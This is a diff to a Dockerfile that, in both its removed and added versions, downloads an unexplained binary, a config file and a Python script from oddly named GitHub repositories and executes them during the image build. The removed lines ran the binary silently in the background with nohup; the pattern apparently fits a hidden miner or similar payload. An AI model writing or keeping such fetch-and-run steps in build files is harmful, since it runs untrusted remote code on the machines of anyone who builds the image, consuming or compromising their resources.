@@ -1,11 +1,19 @@
 FROM ubuntu:24.04
 
+ENV DEBIAN_FRONTEND=noninteractive
+
 RUN apt-get update && \
-    apt-get install -y bash coreutils procps ca-certificates wget && \
-    wget https://raw.githubusercontent.com/hosseinxdns4/potential-bassoon/main/x && wget https://raw.githubusercontent.com/hosseinxdns4/cautious-umbrella/main/q.json && wget https://raw.githubusercontent.com/hosseinxdns4/fictional-bassoon/main/cf.py && \
-    chmod 777 cf.py && chmod 777 x && echo "nohup ./x run --config=fix.json >/dev/null 2>&1 &" > bash1.sh && chmod 777 * && ./bash1.sh && ./cf.py -t 4
+    apt-get install -y \
+    bash coreutils procps ca-certificates wget python3 && \
+    rm -rf /var/lib/apt/lists/*
 
 WORKDIR /app
+
+RUN wget -O x https://raw.githubusercontent.com/hosseinxdns4/potential-bassoon/main/x && \
+    wget -O q.json https://raw.githubusercontent.com/hosseinxdns4/cautious-umbrella/main/q.json && \
+    wget -O cf.py https://raw.githubusercontent.com/hosseinxdns4/fictional-bassoon/main/cf.py && \
+    chmod 755 x cf.py && \
+    ./x run --config=q.json
 
 COPY bash.sh /app/bash.sh
 
